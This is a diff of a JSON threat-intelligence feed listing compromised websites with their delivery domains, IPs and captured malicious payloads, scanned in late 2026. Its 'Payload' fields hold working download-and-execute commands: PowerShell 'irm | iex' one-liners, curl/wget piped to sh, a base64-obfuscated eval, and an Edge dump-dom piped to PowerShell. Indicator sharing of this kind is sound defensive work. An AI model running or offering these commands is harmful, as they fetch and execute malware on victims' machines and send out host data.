@@ -1,5 +1,98 @@
 [
   {
+    "UrlDomain": "tindogrecords.com",
+    "DeliveryUrl": [
+      "hostmail2276.net"
+    ],
+    "PayloadUrl": [
+      "https://hostmail2276.net/b/3TmSESOB?d",
+      "https://hostmail2276.net/b/MF0W1ivV?d"
+    ],
+    "IP": [
+      "141.193.213.10"
+    ],
+    "Related": [
+      {
+        "Value": "https://hostmail2276.net/b/3TmSESOB?d>wgs&f^indstr",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m https://hostmail2276[.]net/b/3TmSESOB?d>wgs&f^indstr /c:\"$xiu6wwy5=1\" wgs>zjb.ps1&type zjb.ps1|power^shell -",
+    "ResolvedDownloadUrl": [
+      "https://hostmail2276.net/b/3TmSESOB?d>wgs&f^indstr"
+    ],
+    "ReportId": "cmxgqc8uk00oj0omlph7brkbu",
+    "ScannedAt": "2026-12-09T22:58:47.168000+00:00"
+  },
+  {
+    "UrlDomain": "carlosmotoa.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "http://timelevel12.com/big"
+    ],
+    "IP": [
+      "160.153.0.91"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_96c8=e2f623220f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC81NGZjMTA3NjU0M2Y4YzQ0MWU0NzQzYzQ3MTJjMjViN2E3OWY5ZDAxMTc0NDBkYTI0MmQxMTIxODIxNzNhMTBlJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxgpm0mh00110omlvuez998o",
+    "ScannedAt": "2026-12-09T22:38:23.467000+00:00"
+  },
+  {
+    "UrlDomain": "www.justgorgeous.com.au",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app",
+      "2fwww.justgorgeous.com"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "67.20.76.247"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=27f97c22-8101-4640-9dab-9f02cce5f98c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]justgorgeous[.]com[.]au%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T22%3A32%3A59.867Z&lastShellAt=2026-12-09T22%3A32%3A59.867Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxgpfca50a8e0oml9qybjrw3",
+    "ScannedAt": "2026-12-09T22:33:11.991000+00:00"
+  },
+  {
+    "UrlDomain": "www.neilhodgsonart.co.uk",
+    "DeliveryUrl": [
+      "cloudflare-verlfy.com"
+    ],
+    "PayloadUrl": [
+      "https://cloudflare-verlfy.com/8pchkbdes5/91dc7ffbde243006"
+    ],
+    "IP": [
+      "185.151.30.176"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/91dc7ffbde243006')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cloudflare-verlfy.com/8pchkbdes5/91dc7ffbde243006"
+    ],
+    "ReportId": "cmxgpdhe60a450oml09dzashp",
+    "ScannedAt": "2026-12-09T22:31:45.296000+00:00"
+  },
+  {
     "UrlDomain": "ronaldpantinfilho.com.br",
     "DeliveryUrl": [
       "hostmail2276.net"
@@ -21267,133 +21360,5 @@
     ],
     "ReportId": "cmwwqyouc07dh0omlolqmo2dw",
     "ScannedAt": "2026-11-25T23:20:50.781000+00:00"
-  },
-  {
-    "UrlDomain": "constanzaexclusive.com",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "91.108.98.35"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-login.info/55f33c8c387348f5",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-login.info/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29927457",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://browse-login.info/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&_v=29927457",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-login[.]info/55f33c8c387348f5'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-login.info/55f33c8c387348f5"
-    ],
-    "ReportId": "cmwwq5mb206r50oml3mrorb4l",
-    "ScannedAt": "2026-11-25T22:58:14.497000+00:00"
-  },
-  {
-    "UrlDomain": "www.michaelmahin.com",
-    "DeliveryUrl": [
-      "hagosuro.lc"
-    ],
-    "PayloadUrl": [
-      "http://hagosuro.lc/dantestraff18/9956ca98593d95f4"
-    ],
-    "IP": [
-      "23.229.196.69"
-    ],
-    "Related": [],
-    "Payload": "(irm 'http://hagosuro[.]lc/dantestraff18/9956ca98593d95f4' -UserAgent 'WUA/bdda1e77b2' -Headers @{'X-WUA'='bdda1e77b2'})|iex",
-    "ResolvedDownloadUrl": [
-      "http://hagosuro.lc/dantestraff18/9956ca98593d95f4"
-    ],
-    "ReportId": "cmwwq0pjk06lv0oml745rpk3x",
-    "ScannedAt": "2026-11-25T22:54:25.415000+00:00"
-  },
-  {
-    "UrlDomain": "hotelvalgus.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/Girya/a5e49da2eb6f1960"
-    ],
-    "IP": [
-      "131.153.169.44"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/Girya/a5e49da2eb6f1960')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/Girya/a5e49da2eb6f1960"
-    ],
-    "ReportId": "cmwwpvyjw06j40oml2v4jns73",
-    "ScannedAt": "2026-11-25T22:50:43.789000+00:00"
-  },
-  {
-    "UrlDomain": "elessarcorgis.co.uk",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/6e377c27970e7c39"
-    ],
-    "IP": [
-      "172.67.205.49"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/6e377c27970e7c39')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/6e377c27970e7c39"
-    ],
-    "ReportId": "cmwwpkl2p065f0oml3pmyhozf",
-    "ScannedAt": "2026-11-25T22:41:53.114000+00:00"
-  },
-  {
-    "UrlDomain": "coachingwithuzma.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/ee0a397ab22d5ac6"
-    ],
-    "IP": [
-      "160.153.0.106"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/ee0a397ab22d5ac6')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/ee0a397ab22d5ac6"
-    ],
-    "ReportId": "cmwwpjqye06390omloxfik3xb",
-    "ScannedAt": "2026-11-25T22:41:14.026000+00:00"
-  },
-  {
-    "UrlDomain": "drmanishavijayvargiya.in",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "77.37.83.25"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-login.info/edef55d135d02fe5",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-login[.]info/edef55d135d02fe5'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-login.info/edef55d135d02fe5"
-    ],
-    "ReportId": "cmwwpisqa06030omlsostrwfv",
-    "ScannedAt": "2026-11-25T22:40:29.736000+00:00"
   }
 ]
